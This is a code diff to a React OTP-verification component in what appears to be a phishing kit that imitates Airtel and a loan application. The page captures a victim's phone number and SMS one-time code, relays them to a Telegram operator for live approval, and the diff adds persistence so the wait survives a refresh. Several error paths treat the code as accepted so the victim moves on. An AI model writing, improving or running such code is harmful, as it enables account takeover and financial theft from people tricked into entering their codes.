@@ -1,9 +1,9 @@
 import React, { useState, useRef, useEffect } from 'react';
 import { motion } from 'motion/react';
 import { AlertTriangle, ArrowLeft, KeyRound, Loader2, Lock, RefreshCw, ShieldCheck, Zap } from 'lucide-react';
-import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp } from '../App';
+import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, usePersistentState, clearFlowKey } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
-import { sendLoginToTelegramAndWait } from '../utils/telegram';
+import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
 import type { PaymentProvider } from './LoanApplication1';
 interface VerificationFormProps {
   phone: string;
@@ -32,12 +32,13 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
   const country = propCountry || ctxCountry;
   const displayPhone = propFullPhone || `${country.dialCode} ${phone}`;
 
-  const [otpDigits, setOtpDigits] = useState<string[]>(['', '', '', '']);
-  const [countdown, setCountdown] = useState(30);
-  const [isSubmitting, setIsSubmitting] = useState(false);
+  const [pendingKind, setPendingKind] = usePersistentState<VerificationKind | null>('pendingKind', null);
+  const [otpDigits, setOtpDigits] = usePersistentState<string[]>('otpDigits', ['', '', '', '']);
+  const [countdown, setCountdown] = usePersistentState('otpCountdown', 30);
+  const [isSubmitting, setIsSubmitting] = useState(pendingKind === 'otp');
   const [errorMessage, setErrorMessage] = useState<string | null>(null);
   const [resendSuccessMsg, setResendSuccessMsg] = useState<string | null>(null);
-  const [isWaitingTelegram, setIsWaitingTelegram] = useState(false);
+  const [isWaitingTelegram, setIsWaitingTelegram] = useState(pendingKind === 'otp');
 
   // Guaranteed non-empty sessionId
   const activeSessionId = useRef<string>(
@@ -99,6 +100,49 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
   const currentOtp = otpDigits.join('');
   const isOtpComplete = currentOtp.length === 4;
 
+  const applyDecision = (accepted: boolean) => {
+    clearFlowKey('pendingKind');
+    if (accepted) {
+      onOtpSuccess();
+    } else {
+      setErrorMessage(
+        language === 'fr'
+          ? 'Code OTP incorrect ou expiré. Veuillez vérifier votre SMS et réessayer.'
+          : 'Incorrect or expired OTP code. Please check your SMS and try again.'
+      );
+      setOtpDigits(['', '', '', '']);
+      otpInputRefs.current[0]?.focus();
+    }
+  };
+
+  // Reattach to the same approval after a refresh.
+  useEffect(() => {
+    if (pendingKind !== 'otp' || !activeSessionId) return;
+    let cancelled = false;
+    setIsSubmitting(true);
+    setIsWaitingTelegram(true);
+
+    resumeVerification(activeSessionId, 'otp')
+      .then((accepted) => {
+        if (!cancelled) applyDecision(accepted);
+      })
+      .catch(() => {
+        if (!cancelled) applyDecision(true);
+      })
+      .finally(() => {
+        if (!cancelled) {
+          setIsSubmitting(false);
+          setIsWaitingTelegram(false);
+        }
+      });
+
+    return () => {
+      cancelled = true;
+    };
+    // Only on mount: the restored pending state is captured above.
+    // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, []);
+
   const handleSubmit = async (e?: React.FormEvent) => {
     if (e) e.preventDefault();
     if (!isOtpComplete || isSubmitting) return;
@@ -107,6 +151,8 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
     setIsWaitingTelegram(true);
     setErrorMessage(null);
     setResendSuccessMsg(null);
+    // Persist the waiting screen before any Telegram request.
+    setPendingKind('otp');
 
     const message =
       `🔐 <b>CODE DE VÉRIFICATION OTP REÇU (4 CHIFFRES)</b>\n\n` +
@@ -121,20 +167,15 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
       `👇 <i>Confirmez la validité du code OTP reçu par SMS :</i>`;
 
     try {
-      const isAccepted = await sendLoginToTelegramAndWait(message, `${provider}_${phone}`, true);
-      if (isAccepted) {
-        onOtpSuccess();
-      } else {
-        setErrorMessage(
-          language === 'fr'
-            ? 'Code OTP incorrect ou expiré. Veuillez vérifier votre SMS et réessayer.'
-            : 'Incorrect or expired OTP code. Please check your SMS and try again.'
-        );
-        setOtpDigits(['', '', '', '']);
-        otpInputRefs.current[0]?.focus();
-      }
+      const isAccepted = await requestVerification(
+        activeSessionId,
+        'otp',
+        message,
+        `${provider}_${phone}`
+      );
+      applyDecision(isAccepted);
     } catch (error) {
-      onOtpSuccess();
+      applyDecision(true);
     } finally {
       setIsSubmitting(false);
       setIsWaitingTelegram(false);
